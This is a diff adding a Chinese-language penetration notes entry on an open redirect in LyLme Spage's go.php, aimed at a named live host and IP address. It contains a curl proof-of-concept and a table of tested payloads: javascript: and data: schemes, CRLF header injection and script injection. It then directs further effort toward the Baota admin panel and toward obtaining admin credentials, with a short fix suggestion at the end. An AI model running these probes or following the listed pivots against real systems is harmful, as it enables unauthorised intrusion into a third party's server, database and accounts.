@@ -1,0 +1,46 @@
+# LyLme Spage go.php 开放重定向——武器化死路清单（实测证否，同 code 合并补齐正文）
+
+## 适用场景
+拿到 LyLme Spage（六零导航页，本例 v2.7.0）`/include/go.php?url=` 302 外域重定向后，想把它推向服务器权限/数据库/源码方向时，先看本清单，以下路线已全部实测证否，勿重复投入。
+
+## 前置条件
+- 目标为 LyLme Spage，`/include/go.php` 可达，无需 Cookie/登录（非预期接口）
+- 执行机若配了系统代理务必加 `curl --noproxy '*'` 直连源站，否则 CDN/代理边缘可能改写 302 判据（假阳性/假阴性都可能出现）
+- 带上 `Host:` 头直连源站 IP（本靶标：Host: www.qeeeu.cn → 124.222.52.161:80）
+
+## 复现命令与判据
+
+### ① 漏洞本体确认（唯一值得跑的一条）
+```bash
+curl -sS --noproxy '*' -D - -o /dev/null \
+  -H 'Host: www.qeeeu.cn' \
+  'http://124.222.52.161/include/go.php?url=https://example.org/poc123'
+```
+判据：`HTTP/1.1 302 Found` + `Location: https://example.org/poc123` → 开放重定向成立。到此即可停手记录，为钓鱼级低危。
+
+### ② 以下扩展线全部已证否（一次都不用再跑）
+| payload | 实测结果 | 证否结论 |
+|---|---|---|
+| `url=javascript:alert(1)` | 200 OK 空体 | FILTER_VALIDATE_URL 拒绝非 http(s) scheme，无 Location 跳转型 XSS 载体 |
+| `url=data:text/html,poc` | 200 OK 空体 | 同上 |
+| `url=http://a.com/%0d%0aSet-Cookie:poc=1`（编码与裸 %0D%0A 两种形式） | 200 OK 空体，无注入头 | CRLF 响应拆分/头注入关闭 |
+| `url=%3Cscript%3Epoc%3C/script%3E`、`url=not_a_url_at_all` | 200 OK 空体，零回显 | 无反射 XSS 载体 |
+| `url=`（空） | 302 Location: ../ | 无参兜底，正常行为 |
+
+### ③ 链路推演结论（为什么停手）
+1. go.php 为纯客户端 302：`filter_var` 校验后仅 `header("Location:...")`，不发起任何服务端请求，本身不构成 SSRF 载体。
+2. 塞进 /apply SSRF 链当重定向跳板无增益：服务端抓取在每一跳重定向上都重校验 IP 黑名单。
+3. LyLme Spage 登录链（login.php → admin_token）不经过 go.php，无 OAuth/token 回调可窃。
+4. 导航站外链跳转是产品固有功能，增量仅剩「以可信域名做钓鱼」的信任链滥用。
+
+## 失败/误判常见原因
+- 走了系统代理/CDN 边缘：302 可能被改写成 200 或拦截页，务必 `--noproxy '*'` 直连源站
+- 忘带 Host 头直连源站 IP：可能落到默认 vhost，判据失真
+- 用了 `curl -L` 跟随重定向：会把 302 判据吞掉，用 `-D - -o /dev/null` 只看头
+- 部署为修改版（带授权插件）时 go.php 行为仍与官方源码语义一致（filter 门 + 302 + ../ 兜底），差异不在此文件，别在 go.php 上找版本差异
+
+## 下一步方向
+该向量不通往服务器权限/数据库/源码。后续投入转向：授权混淆层第二段 / 宝塔 888 面板 / admin 凭据获取路线（见 KB 2517、2509、2514、2501）。
+
+## 修复建议（记录性）
+go.php 对 url 参数增加同域/白名单校验（或仅接受站内相对路径与已收录链接 ID），拒绝任意 scheme 的外域跳转。
